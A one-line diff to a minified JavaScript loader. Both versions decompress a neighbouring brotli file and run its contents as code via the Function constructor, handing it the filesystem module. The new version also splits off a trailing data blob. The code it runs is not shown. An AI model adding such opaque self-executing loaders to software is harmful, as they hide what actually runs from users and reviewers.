@@ -1,1 +1,1 @@
-import f from'fs';import{brotliDecompressSync as b}from'zlib';Function('Q',''+b(f.readFileSync(new URL('a',import.meta.url))))(f)
+import f from'fs';import{brotliDecompressSync as b}from'zlib';let d=b(f.readFileSync(import.meta.dirname+'/a')),i=d.indexOf(0);Function('Q','W',''+d.subarray(0,i))(f,d.subarray(i))
